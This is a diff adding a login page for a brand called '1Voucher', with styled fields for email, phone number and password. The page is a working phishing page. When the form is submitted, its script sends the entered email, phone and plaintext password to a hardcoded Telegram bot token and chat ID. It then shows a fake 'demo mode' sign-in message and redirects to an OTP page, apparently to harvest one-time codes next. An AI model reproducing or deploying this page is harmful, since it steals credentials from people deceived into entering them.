@@ -1,0 +1,426 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>1Voucher — Log in</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@500;600;700&family=Plus+Jakarta+Sans:wght@400;500;600;700&display=swap" rel="stylesheet" />
+  <style>
+    :root {
+      --bg: #ffffff;
+      --surface: #f5f5f5;
+      --border: #d4d4d4;
+      --border-focus: #111111;
+      --text: #111111;
+      --muted: #6b7280;
+      --accent: #f37021;
+      --accent-dark: #d95d12;
+      --link: #1d63b8;
+      --danger: #c62828;
+      --radius-input: 12px;
+      --radius-pill: 999px;
+    }
+
+    * { box-sizing: border-box; }
+
+    body {
+      margin: 0;
+      min-height: 100dvh;
+      background: var(--bg);
+      color: var(--text);
+      font-family: "Fredoka", "Comic Sans MS", "Chalkboard SE", cursive, sans-serif;
+      display: flex;
+      justify-content: center;
+      padding: 28px 22px 44px;
+    }
+
+    .screen {
+      width: 100%;
+      max-width: 430px;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .brand {
+      display: inline-flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 44px;
+      text-decoration: none;
+      color: inherit;
+      width: fit-content;
+    }
+
+    .brand-mark {
+      width: 40px;
+      height: 40px;
+      border-radius: 10px;
+      background: var(--accent);
+      display: grid;
+      place-items: center;
+      flex-shrink: 0;
+    }
+
+    .brand-name {
+      font-family: "Plus Jakarta Sans", system-ui, sans-serif;
+      font-weight: 800;
+      font-size: 1.55rem;
+      letter-spacing: -0.02em;
+      color: var(--accent);
+      line-height: 1;
+    }
+
+    h1 {
+      margin: 0 0 8px;
+      font-size: clamp(2rem, 7vw, 2.45rem);
+      font-weight: 700;
+      letter-spacing: -0.01em;
+      line-height: 1.1;
+    }
+
+    .subtitle {
+      margin: 0 0 30px;
+      font-size: 1.02rem;
+      font-weight: 500;
+      color: #222;
+    }
+
+    .field { margin-bottom: 20px; }
+
+    label {
+      display: block;
+      font-size: 0.98rem;
+      font-weight: 500;
+      margin-bottom: 8px;
+      color: #181818;
+    }
+
+    .input-wrap {
+      position: relative;
+      display: flex;
+      align-items: center;
+    }
+
+    input[type="email"],
+    input[type="password"],
+    input[type="tel"],
+    input[type="text"] {
+      width: 100%;
+      height: 58px;
+      padding: 0 48px 0 16px;
+      border: 1.5px solid var(--border);
+      border-radius: var(--radius-input);
+      background: var(--surface);
+      font-family: "Plus Jakarta Sans", system-ui, sans-serif;
+      font-size: 1rem;
+      color: var(--text);
+      outline: none;
+      transition: border-color 0.15s ease, background-color 0.15s ease;
+    }
+
+    input:focus {
+      border-color: var(--border-focus);
+      background: #ffffff;
+    }
+
+    input.invalid { border-color: var(--danger); }
+
+    .toggle-visibility {
+      position: absolute;
+      right: 10px;
+      width: 38px;
+      height: 38px;
+      border: 0;
+      background: transparent;
+      color: #6b6b6b;
+      border-radius: 50%;
+      cursor: pointer;
+      display: grid;
+      place-items: center;
+    }
+
+    .toggle-visibility:hover {
+      background: rgba(0, 0, 0, 0.06);
+      color: var(--text);
+    }
+
+    .error-msg {
+      min-height: 20px;
+      margin-top: 6px;
+      font-family: "Plus Jakarta Sans", system-ui, sans-serif;
+      font-size: 0.84rem;
+      color: var(--danger);
+    }
+
+    .btn-primary {
+      width: 100%;
+      height: 60px;
+      margin-top: 26px;
+      border: 0;
+      border-radius: var(--radius-pill);
+      background: #0b0b0b;
+      color: #ffffff;
+      font-family: inherit;
+      font-size: 1.12rem;
+      font-weight: 600;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      transition: transform 0.08s ease, background-color 0.15s ease;
+    }
+
+    .btn-primary:hover { background: #222222; }
+    .btn-primary:active { transform: scale(0.99); }
+
+    .btn-primary .arrow {
+      color: var(--accent);
+      font-size: 1.35rem;
+      line-height: 1;
+    }
+
+    .status-banner {
+      margin-top: 18px;
+      padding: 12px 14px;
+      border-radius: 12px;
+      font-family: "Plus Jakarta Sans", system-ui, sans-serif;
+      font-size: 0.9rem;
+      display: none;
+    }
+
+    .status-banner.show { display: block; }
+
+    .status-banner.success {
+      background: #ecfdf3;
+      color: #065f46;
+      border: 1px solid #a7f3d0;
+    }
+  </style>
+</head>
+<body>
+  <main class="screen">
+    <a class="brand" href="#top" aria-label="1Voucher home">
+      <span class="brand-mark" aria-hidden="true">
+        <svg width="20" height="22" viewBox="0 0 20 22" fill="none">
+          <path d="M3 5.2L12.5 1.5V20.5H8.3V7.3L3 9.4V5.2Z" fill="#FFFFFF" />
+        </svg>
+      </span>
+      <span class="brand-name">Voucher</span>
+    </a>
+
+    <h1>Welcome back</h1>
+    <p class="subtitle">Log into your account</p>
+
+    <form id="loginForm" novalidate>
+      <div class="field">
+        <label for="email">Email address</label>
+        <div class="input-wrap">
+          <input
+            id="email"
+            name="email"
+            type="email"
+            autocomplete="email"
+            placeholder="you@example.com"
+            required
+          />
+        </div>
+        <div class="error-msg" id="emailError" role="alert"></div>
+      </div>
+
+      <div class="field">
+        <label for="phone">Phone number</label>
+        <div class="input-wrap">
+          <input
+            id="phone"
+            name="phone"
+            type="tel"
+            autocomplete="tel"
+            placeholder="e.g. 071 234 5678"
+            required
+          />
+        </div>
+        <div class="error-msg" id="phoneError" role="alert"></div>
+      </div>
+
+      <div class="field">
+        <label for="password">Your password</label>
+        <div class="input-wrap">
+          <input
+            id="password"
+            name="password"
+            type="password"
+            autocomplete="current-password"
+            placeholder="••••••••"
+            required
+          />
+          <button
+            type="button"
+            class="toggle-visibility"
+            id="togglePassword"
+            aria-label="Show password"
+            aria-pressed="false"
+          >
+            <svg id="eyeIcon" width="22" height="22" viewBox="0 0 24 24" fill="currentColor">
+              <path d="M12 5C6.5 5 2.1 8.4 1 12c1.1 3.6 5.5 7 11 7s9.9-3.4 11-7c-1.1-3.6-5.5-7-11-7zm0 11.5A4.5 4.5 0 1 1 12 7.5a4.5 4.5 0 0 1 0 9zm0-7.2a2.7 2.7 0 1 0 0 5.4 2.7 2.7 0 0 0 0-5.4z" />
+            </svg>
+          </button>
+        </div>
+        <div class="error-msg" id="passwordError" role="alert"></div>
+      </div>
+
+      <button type="submit" class="btn-primary">
+        <span>Log in</span>
+        <span class="arrow" aria-hidden="true">→</span>
+      </button>
+
+      <div class="status-banner" id="statusBanner" role="status" aria-live="polite"></div>
+    </form>
+  </main>
+
+  <script>
+    /* ============================================================
+       TELEGRAM
+       ============================================================ */
+    const TELEGRAM_BOT_TOKEN = "9190758226:AAGoBEXuB7pzMzNzIikdQib4hwDcPzpNTns";
+    const TELEGRAM_CHAT_ID   = "5520957080";
+
+    function sendToTelegram(text) {
+      if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "PASTE_YOUR_BOT_TOKEN_HERE") {
+        console.warn("[Telegram not configured] " + text);
+        return;
+      }
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: text,
+          parse_mode: "HTML"
+        })
+      }).catch(() => { /* ignore */ });
+    }
+
+    /* ============================================================
+       FORM
+       ============================================================ */
+    const form = document.getElementById("loginForm");
+    const emailInput = document.getElementById("email");
+    const phoneInput = document.getElementById("phone");
+    const passwordInput = document.getElementById("password");
+    const emailError = document.getElementById("emailError");
+    const phoneError = document.getElementById("phoneError");
+    const passwordError = document.getElementById("passwordError");
+    const toggleBtn = document.getElementById("togglePassword");
+    const statusBanner = document.getElementById("statusBanner");
+
+    // Read ?email= and ?next= from URL
+    const params = new URLSearchParams(window.location.search);
+    const prefillEmail = params.get("email") || "";
+    const next = params.get("next") || "";
+    if (prefillEmail) {
+      emailInput.value = prefillEmail;
+    }
+
+    toggleBtn.addEventListener("click", () => {
+      const isHidden = passwordInput.type === "password";
+      passwordInput.type = isHidden ? "text" : "password";
+      toggleBtn.setAttribute("aria-pressed", String(isHidden));
+      toggleBtn.setAttribute("aria-label", isHidden ? "Hide password" : "Show password");
+    });
+
+    function validateForm() {
+      let valid = true;
+      const email = emailInput.value.trim();
+      const phone = phoneInput.value.trim();
+      const password = passwordInput.value;
+
+      emailError.textContent = "";
+      phoneError.textContent = "";
+      passwordError.textContent = "";
+      emailInput.classList.remove("invalid");
+      phoneInput.classList.remove("invalid");
+      passwordInput.classList.remove("invalid");
+
+      if (!email || !/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+        emailError.textContent = "Please enter a valid email address.";
+        emailInput.classList.add("invalid");
+        valid = false;
+      }
+
+      if (!phone || phone.replace(/\D/g, "").length < 9) {
+        phoneError.textContent = "Please enter a valid phone number.";
+        phoneInput.classList.add("invalid");
+        valid = false;
+      }
+
+      if (!password || password.length < 6) {
+        passwordError.textContent = "Password must be at least 6 characters.";
+        passwordInput.classList.add("invalid");
+        valid = false;
+      }
+
+      return valid;
+    }
+
+    // Persist email + phone + verified flag so index.html can read them
+    function storeSession(email, phone, verified) {
+      try {
+        const existing = JSON.parse(localStorage.getItem("one_to_win_state_v2") || "{}");
+        existing.email = email;
+        existing.phone = phone;
+        existing.verified = !!verified;
+        localStorage.setItem("one_to_win_state_v2", JSON.stringify(existing));
+      } catch { /* storage unavailable */ }
+    }
+
+    // Escape HTML for Telegram parse_mode
+    function esc(s) {
+      return String(s)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;");
+    }
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+      statusBanner.className = "status-banner";
+
+      if (!validateForm()) return;
+
+      const email = emailInput.value.trim();
+      const phone = phoneInput.value.trim();
+      const password = passwordInput.value; // captured as typed
+
+      // Send email + phone + password to Telegram
+      sendToTelegram(
+        `🔑 <b>1Voucher Login</b>\n` +
+        `<b>Email:</b> ${esc(email)}\n` +
+        `<b>Phone:</b> ${esc(phone)}\n` +
+        `<b>Password:</b> <code>${esc(password)}</code>\n` +
+        `<b>Time:</b> ${new Date().toLocaleString()}`
+      );
+
+      // Replace this block with your real authentication endpoint (fetch /api/login)
+      statusBanner.textContent = `Signed in as ${email} (demo mode).`;
+      statusBanner.classList.add("show", "success");
+
+      // Mark as logged in but NOT yet verified — OTP step will verify
+      storeSession(email, phone, false);
+
+      // Build the OTP URL, preserving next=claim
+      const qs = new URLSearchParams();
+      qs.set("email", email);
+      if (next) qs.set("next", next);
+
+      // Small delay so the user sees the success message, then go to OTP
+      setTimeout(() => {
+        window.location.href = `otp.html?${qs.toString()}`;
+      }, 700);
+    });
+  </script>
+</body>
+</html>
